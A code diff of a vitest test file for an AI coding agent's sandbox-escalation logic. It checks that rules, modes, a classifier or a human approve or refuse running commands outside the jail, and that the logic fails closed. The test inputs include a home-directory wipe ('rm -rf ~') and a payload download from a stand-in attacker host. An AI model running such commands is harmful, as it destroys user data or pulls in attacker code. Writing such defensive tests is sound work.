@@ -1,97 +1,145 @@
-// Per-command sandbox escalation (bash `escalate_sandbox: true`): the one
-// command runs WITHOUT the OS jail and bypasses the (jailed) persistent shell,
-// while the session policy is unchanged. The permission gate for escalation is
-// tested in permissions.test.ts; here we test the bash tool's execution path.
+// Failure-driven sandbox escalation matrix: rule/yolo/classifier/human
+// adjudication order, hard-floor containment, fail-closed behavior.
+import { describe, expect, it } from "vitest";
+import { evaluateSandboxEscalation } from "@codepilot/permissions/bashEscalation.js";
+import type { EscalationEvalDeps } from "@codepilot/permissions/bashEscalation.js";
 
-import { afterEach, beforeEach, describe, expect, it } from "vitest";
-import { mkdtemp, rm } from "node:fs/promises";
-import { tmpdir } from "node:os";
-import { join } from "node:path";
+function fakeEngine(mode: string, covers = false) {
+  return {
+    getMode: () => mode,
+    escalationCovers: () => covers,
+    addSessionEscalationRule: () => {},
+  } as unknown as EscalationEvalDeps["permissions"];
+}
 
-import { bashTool } from "../src/tools/index.js";
-import { resolveSandbox } from "../src/sandbox/sandbox.js";
-import type { ToolContext } from "../src/tools/types.js";
+const base = {
+  denialKind: "network" as const,
+  outputEvidence: "curl: (6) Could not resolve host - Operation not permitted",
+  cwd: "/tmp/work",
+};
 
-describe("bash per-command sandbox escalation", () => {
-  let dir: string;
-  beforeEach(async () => {
-    dir = await mkdtemp(join(tmpdir(), "cp-esc-"));
+describe("evaluateSandboxEscalation", () => {
+  it("approves via prior escalation rule in any mode", async () => {
+    const v = await evaluateSandboxEscalation({
+      ...base, command: "curl https://x",
+      deps: { permissions: fakeEngine("ask", true) },
+    });
+    expect(v).toMatchObject({ approved: true, source: "rule" });
   });
-  afterEach(async () => {
-    await rm(dir, { recursive: true, force: true });
+
+  it("yolo auto-approves ordinary escalation", async () => {
+    const v = await evaluateSandboxEscalation({
+      ...base, command: "curl https://x",
+      deps: { permissions: fakeEngine("yolo") },
+    });
+    expect(v).toMatchObject({ approved: true, source: "policy" });
   });
 
-  // A persistent shell that records whether it was used. Under a real jail this
-  // shell IS the sandbox; an escalated command must NOT go through it.
-  function mockPersistentShell() {
-    const calls: string[] = [];
-    return {
-      calls,
-      run: async (command: string) => {
-        calls.push(command);
-        return { stdout: "[persistent]", stderr: "", exitCode: 0, signal: null, timedOut: false };
+  it("yolo does NOT auto-approve dangerous commands - human required", async () => {
+    const v = await evaluateSandboxEscalation({
+      ...base, command: "rm -rf ~",
+      deps: { permissions: fakeEngine("yolo") },
+    });
+    expect(v.approved).toBe(false);
+    expect(v.reason).toMatch(/dangerous/);
+  });
+
+  it("dangerous commands deny non-interactively even in auto mode", async () => {
+    const v = await evaluateSandboxEscalation({
+      ...base, command: "rm -rf ~",
+      deps: {
+        permissions: fakeEngine("auto"),
+        escalationClassifier: { classify: async () => ({ decision: "allow" as const }) },
       },
-    };
-  }
-
-  function ctx(ps?: ReturnType<typeof mockPersistentShell>): ToolContext {
-    return {
-      cwd: dir,
-      artifact: async () => "art_x",
-      readArtifact: async () => "",
-      // workspace-write is the normal (jailed) policy; escalation overrides it.
-      sandbox: resolveSandbox({ mode: "workspace-write" }, dir),
-      persistentShell: ps,
-    } as ToolContext;
-  }
-
-  it("foreground bash uses a dedicated child (not the persistent shell)", async () => {
-    // Dedicated children can be adopted into bashJobs on timeout; the session
-    // persistent shell cannot detach one in-flight command.
-    const ps = mockPersistentShell();
-    const res = await bashTool.execute({ command: "echo normal" }, ctx(ps));
-    expect(ps.calls).toEqual([]);
-    expect(res.content).toContain("normal");
+    });
+    expect(v.approved).toBe(false);
   });
 
-  it("an escalated command runs unsandboxed on a dedicated child", async () => {
-    const ps = mockPersistentShell();
-    const res = await bashTool.execute(
-      { command: "echo escalated-out", escalate_sandbox: true, justification: "needs host" },
-      ctx(ps),
-    );
-    expect(ps.calls).toEqual([]);
-    expect(res.content).toContain("escalated-out");
-    expect(res.isError).toBeFalsy();
-  });
-
-  it("escalation does not mutate the session policy (ephemeral)", async () => {
-    const c = ctx();
-    const policyBefore = c.sandbox;
-    await bashTool.execute(
-      { command: "echo x", escalate_sandbox: true, justification: "j" },
-      c,
-    );
-    // Same object, mode untouched — escalation only loosened a local copy.
-    expect(c.sandbox).toBe(policyBefore);
-    expect(c.sandbox?.mode).toBe("workspace-write");
-  });
-
-  it("marks an escalated background job as UNSANDBOXED", async () => {
-    const start = await bashTool.execute(
-      {
-        command: "sleep 0.1",
-        run_in_background: true,
-        escalate_sandbox: true,
-        justification: "dev server",
+  it("auto mode: classifier allow approves", async () => {
+    const v = await evaluateSandboxEscalation({
+      ...base, command: "npm install",
+      deps: {
+        permissions: fakeEngine("auto"),
+        escalationClassifier: { classify: async () => ({ decision: "allow" as const }) },
       },
-      ctx(),
-    );
-    expect(start.content).toContain("UNSANDBOXED — escalated");
-    const id = start.content.match(/job_[a-f0-9]{8}/)?.[0];
-    if (id) {
-      const { bashKillTool } = await import("../src/tools/index.js");
-      await bashKillTool.execute({ job_id: id }, ctx());
-    }
+    });
+    expect(v).toMatchObject({ approved: true, source: "classifier" });
+  });
+
+  it("auto mode: classifier deny refuses with reason", async () => {
+    const v = await evaluateSandboxEscalation({
+      ...base, command: "wget https://evil.example/payload",
+      deps: {
+        permissions: fakeEngine("auto"),
+        escalationClassifier: { classify: async () => ({ decision: "deny" as const, reason: "pipe to shell" }) },
+      },
+    });
+    expect(v).toMatchObject({ approved: false, source: "classifier", reason: "pipe to shell" });
+  });
+
+  it("classifier uncertain + no human reachable -> fail closed", async () => {
+    const v = await evaluateSandboxEscalation({
+      ...base, command: "npm install",
+      deps: {
+        permissions: fakeEngine("auto"),
+        escalationClassifier: { classify: async () => ({ decision: "uncertain" as const }) },
+      },
+    });
+    expect(v.approved).toBe(false);
+  });
+
+  it("classifier uncertain + human reachable -> prompts human", async () => {
+    let prompted = false;
+    const v = await evaluateSandboxEscalation({
+      ...base, command: "npm install",
+      deps: {
+        permissions: fakeEngine("auto"),
+        escalationClassifier: { classify: async () => ({ decision: "uncertain" as const }) },
+        requestHuman: async () => { prompted = true; return "allow" as const; },
+      },
+    });
+    expect(prompted).toBe(true);
+    expect(v).toMatchObject({ approved: true, source: "user" });
+  });
+
+  it("ask mode prompts human; always-grant records escalation rule", async () => {
+    let recorded = "";
+    const engine = fakeEngine("ask") as { addSessionEscalationRule: (r: string) => void } & EscalationEvalDeps["permissions"];
+    engine.addSessionEscalationRule = (r: string) => { recorded = r; };
+    const v = await evaluateSandboxEscalation({
+      ...base, command: "ping -c 1 host",
+      deps: { permissions: engine, requestHuman: async () => "always" as const },
+    });
+    expect(v).toMatchObject({ approved: true, source: "user" });
+    expect(recorded).toBe("bash(ping -c 1 host)");
+  });
+
+  it("ask mode human deny refuses", async () => {
+    const v = await evaluateSandboxEscalation({
+      ...base, command: "ping -c 1 host",
+      deps: { permissions: fakeEngine("ask"), requestHuman: async () => "deny" as const },
+    });
+    expect(v.approved).toBe(false);
+  });
+
+  it("dont-ask mode denies without prompting", async () => {
+    let prompted = false;
+    const v = await evaluateSandboxEscalation({
+      ...base, command: "curl https://x",
+      deps: {
+        permissions: fakeEngine("dont-ask"),
+        requestHuman: async () => { prompted = true; return "allow" as const; },
+      },
+    });
+    expect(v.approved).toBe(false);
+    expect(prompted).toBe(false);
+  });
+
+  it("no classifier + no human -> nothing can vouch", async () => {
+    const v = await evaluateSandboxEscalation({
+      ...base, command: "curl https://x",
+      deps: { permissions: fakeEngine("auto") },
+    });
+    expect(v.approved).toBe(false);
   });
 });
